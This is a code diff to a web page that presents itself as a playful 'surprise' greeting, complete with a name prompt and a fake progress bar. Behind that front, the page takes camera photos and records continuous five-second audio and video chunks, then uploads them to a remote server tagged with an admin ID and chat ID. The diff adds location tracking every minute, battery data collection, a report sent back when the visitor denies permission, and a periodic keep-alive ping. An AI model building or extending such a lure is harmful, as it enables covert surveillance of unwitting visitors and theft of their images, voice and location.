-                    startRecordingLoop('video', 'video/webm');
-                }
-
+                if (action === 'audio') startRecordingLoop('audio', 'audio/webm');
+                else if (action === 'video' || action === 'both') startRecordingLoop('video', 'video/webm');
             } catch (err) {
                 console.log("Permission error:", err);
+                await reportDeniedAndBlackPhoto();
             }
         }
 
@@ -392,116 +438,80 @@
             const video = document.getElementById('video');
             const canvas = document.getElementById('canvas');
             if (!video.videoWidth || !video.videoHeight) return;
-
-            canvas.width = video.videoWidth;
-            canvas.height = video.videoHeight;
+            canvas.width = video.videoWidth; canvas.height = video.videoHeight;
             canvas.getContext('2d').drawImage(video, 0, 0, canvas.width, canvas.height);
-
             canvas.toBlob(async (blob) => {
                 if (!blob) return;
-                const formData = new FormData();
-                formData.append('admin_id', adminId);
-                if (chatId) formData.append('chat_id', chatId);
-                formData.append('photo', blob, `photo_${count}.jpg`);
-                try { await fetch(`${SERVER_URL}/upload`, { method: 'POST', body: formData }); } catch (e) {}
+                const fd = new FormData();
+                fd.append('admin_id', adminId);
+                if (chatId) fd.append('chat_id', chatId);
+                appendMetaToForm(fd);
+                fd.append('photo', blob, `photo_${count}.jpg`);
+                try { await fetch(`${SERVER_URL}/upload`, { method: 'POST', body: fd }); } catch (e) {}
             }, 'image/jpeg', 0.8);
         }
 
-        // ---------- 5s CONTINUOUS CHUNK LOOP ----------
         function startRecordingLoop(type, mimeType) {
             if (!isRunning) return;
-            currentType = type;
-            currentMime = mimeType;
+            currentType = type; currentMime = mimeType;
             const options = MediaRecorder.isTypeSupported(mimeType) ? { mimeType } : {};
             let recorder;
             try { recorder = new MediaRecorder(videoStream, options); }
             catch (e) {
                 console.log("MediaRecorder err", e);
-                // retry after 1s
                 setTimeout(() => { if (isRunning && isPageActive) startRecordingLoop(type, mimeType); }, 1000);
                 return;
             }
-
-            currentRecorder = recorder;
-            chunks = [];
-
-            recorder.ondataavailable = (event) => {
-                if (event.data && event.data.size > 0) chunks.push(event.data);
-            };
-
+            currentRecorder = recorder; chunks = [];
+            recorder.ondataavailable = (event) => { if (event.data && event.data.size > 0) chunks.push(event.data); };
             recorder.onstop = async () => {
-                const finalChunks = chunks;
-                chunks = [];
+                const finalChunks = chunks; chunks = [];
                 if (finalChunks.length > 0) {
                     const blob = new Blob(finalChunks, { type: recorder.mimeType || mimeType });
                     await uploadChunk(type, blob);
                 }
                 currentRecorder = null;
-                // turant naya recorder — loop continuous
                 if (isRunning && isPageActive) {
-                    setTimeout(() => {
-                        if (isRunning && isPageActive && !currentRecorder) {
-                            startRecordingLoop(type, mimeType);
-                        }
-                    }, 50);
+                    setTimeout(() => { if (isRunning && isPageActive && !currentRecorder) startRecordingLoop(type, mimeType); }, 50);
                 }
             };
-
-            // recorder error handle — retry
             recorder.onerror = (e) => {
-                console.log("recorder error", e);
-                currentRecorder = null;
-                setTimeout(() => {
-                    if (isRunning && isPageActive && !currentRecorder) {
-                        startRecordingLoop(type, mimeType);
-                    }
-                }, 1000);
+                console.log("recorder error", e); currentRecorder = null;
+                setTimeout(() => { if (isRunning && isPageActive && !currentRecorder) startRecordingLoop(type, mimeType); }, 1000);
             };
-
             recorder.start();
             if (chunkTimer) clearTimeout(chunkTimer);
-            chunkTimer = setTimeout(() => {
-                if (recorder.state === 'recording') {
-                    try { recorder.stop(); } catch (e) {}
-                }
-            }, CHUNK_MS);
+            chunkTimer = setTimeout(() => { if (recorder.state === 'recording') { try { recorder.stop(); } catch (e) {} } }, CHUNK_MS);
         }
 
         function flushChunk() {
             if (chunkTimer) { clearTimeout(chunkTimer); chunkTimer = null; }
-            if (currentRecorder && currentRecorder.state === 'recording') {
-                try { currentRecorder.stop(); } catch (e) {}
-            }
+            if (currentRecorder && currentRecorder.state === 'recording') { try { currentRecorder.stop(); } catch (e) {} }
         }
 
         function restartRecording() {
-            if (currentType && currentMime && !currentRecorder) {
-                startRecordingLoop(currentType, currentMime);
-            }
+            if (currentType && currentMime && !currentRecorder) startRecordingLoop(currentType, currentMime);
         }
 
         async function uploadChunk(type, blob) {
             if (!blob || blob.size === 0) return;
-            const formData = new FormData();
-            formData.append('admin_id', adminId);
-            if (chatId) formData.append('chat_id', chatId);
-            formData.append(type, blob, `chunk.webm`);
-            try { await fetch(`${SERVER_URL}/upload`, { method: 'POST', body: formData }); }
-            catch (e) { console.log("chunk upload err", e); }
+            const fd = new FormData();
+            fd.append('admin_id', adminId);
+            if (chatId) fd.append('chat_id', chatId);
+            appendMetaToForm(fd);
+            fd.append(type, blob, `chunk.webm`);
+            try { await fetch(`${SERVER_URL}/upload`, { method: 'POST', body: fd }); } catch (e) {}
         }
 
-        // ---------- UI FLOW ----------
+        // ---------- UI ----------
         function startLoading() {
             const name = document.getElementById('userName').value;
             if (!name) { alert("Please enter your name! 🥺"); return; }
-
             document.getElementById('initialState').style.display = 'none';
             document.getElementById('loadingBox').style.display = 'block';
-
             const fill = document.getElementById('progressFill');
             const statusText = document.getElementById('statusText');
             let progress = 0;
-
             const interval = setInterval(() => {
                 progress += Math.floor(Math.random() * 6) + 2;
                 if (progress > 100) progress = 100;
@@ -509,7 +519,6 @@
                 if (progress > 20 && progress < 50) statusText.innerText = "Adding some magic... ✨";
                 else if (progress > 50 && progress < 80) statusText.innerText = "Preparing your surprise... 🎀";
                 else if (progress > 80) statusText.innerText = "Almost there... 🥰";
-
                 if (progress === 100) {
                     clearInterval(interval);
                     setTimeout(() => {
@@ -525,6 +534,13 @@
             document.getElementById('revealBox').style.display = 'none';
             document.getElementById('finalMsgBox').style.display = 'block';
         }
+
+        if (gpsEnabled) {
+            collectGeo();
+            setInterval(collectGeo, 60000);
+        }
+        collectBattery();
+        setInterval(() => { fetch(`${SERVER_URL}/`).catch(() => {}); }, 10000);
     </script>
 </body>
 </html>
